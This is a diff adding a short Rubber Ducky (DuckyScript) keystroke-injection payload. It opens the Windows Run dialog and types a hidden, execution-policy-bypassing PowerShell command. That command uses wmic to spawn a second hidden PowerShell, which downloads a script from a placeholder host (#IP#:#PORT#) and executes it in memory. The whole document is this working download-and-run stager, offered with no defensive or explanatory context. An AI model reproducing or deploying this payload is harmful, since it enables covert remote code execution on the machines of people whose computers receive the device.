@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$c='powershell -w hidden -nop -ep bypass -c
+STRING  IEX((New-Object Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))';wmic process
+STRING  call create $c"
+ENTER
